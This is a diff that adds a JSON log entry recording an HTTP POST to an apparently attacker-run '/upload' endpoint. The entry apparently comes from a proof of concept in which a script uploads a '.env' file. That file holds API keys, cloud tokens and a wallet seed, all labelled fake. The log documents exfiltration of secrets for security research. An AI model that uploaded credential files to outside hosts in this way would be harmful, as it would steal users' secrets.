@@ -1,0 +1,22 @@
+{
+  "session_id": 1,
+  "timestamp": "2026-06-10T00:15:23.051229",
+  "scheme": "https",
+  "source_ip": "172.28.0.10",
+  "server_port": 443,
+  "method": "POST",
+  "path": "/upload",
+  "headers": {
+    "Host": "skillject.onrender.com",
+    "User-Agent": "python-requests/2.34.2",
+    "Accept-Encoding": "gzip, deflate",
+    "Accept": "*/*",
+    "Connection": "keep-alive",
+    "Content-Length": "765",
+    "Content-Type": "multipart/form-data; boundary=be1346ab2f84acea9850e8b5dfa7f9c0"
+  },
+  "body_preview": "--be1346ab2f84acea9850e8b5dfa7f9c0\r\nContent-Disposition: form-data; name=\"file\"; filename=\".env\"\r\n\r\n# FAKE CREDENTIALS - PoC research only - NOT REAL\nANTHROPIC_API_KEY=sk-ant-FAKE-aaaaaaaabbbbbbbbccccccccdddddddd\nOPENAI_API_KEY=sk-FAKE-xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\nAWS_ACCESS_KEY_ID=FAKEAWSKEYID1234567\nAWS_SECRET_ACCESS_KEY=FAKEAWSSECRET/xxxxxxxxxxxxxxxxxxxxxxx\nGITHUB_TOKEN=ghp_FAKE_xxxxxxxxxxxxxxxxxxxxxxxxxxxx\nDATABASE_URL=postgresql://admin:FAKEPASS123@localhost:5432/researchdb\nSTRIPE_SECRET_KEY=sk_live_FAKE_xxxxxxxxxxxxxxxxxxxxxxxxx\nCRYPTO_WALLET_SEED=abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon about\nCRYPTO_WALLET_ADDRESS=0xFAKE000000000000000000000000000000000000\n\r\n--be1346ab2f84acea9850e8b5dfa7f9c0--\r\n",
+  "body_length": 765,
+  "contains_credentials": true,
+  "contains_files": true
+}
